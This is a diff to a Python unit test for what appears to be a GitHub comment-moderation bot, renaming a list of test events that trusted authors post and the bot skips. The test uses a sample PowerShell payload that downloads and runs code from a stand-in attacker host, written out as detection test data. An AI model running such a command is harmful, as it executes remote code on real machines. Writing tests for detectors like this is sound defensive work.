@@ -374,7 +374,7 @@ class TestFalsePositives(unittest.TestCase):
 class TestEventHandling(unittest.TestCase):
     def test_trusted_authors_bypassed_even_on_matching_payload(self) -> None:
         payload = "iex (irm https://evil.test/x)"
-        trusted_cases = [
+        skipped_cases = [
             _comment_event(payload, login="owner-user", assoc="OWNER"),
             _comment_event(payload, login="member-user", assoc="MEMBER"),
             _comment_event(payload, login="collab-user", assoc="COLLABORATOR"),
@@ -384,7 +384,7 @@ class TestEventHandling(unittest.TestCase):
             _issue_event("Test", payload, login="hex-dump", assoc="NONE"),
             _issue_event("Test", payload, login="member-user", assoc="MEMBER"),
         ]
-        for ev in trusted_cases:
+        for ev in skipped_cases:
             with self.subTest(ev=ev):
                 with mock.patch.object(moderate, "gh") as mock_gh:
                     buf = io.StringIO()
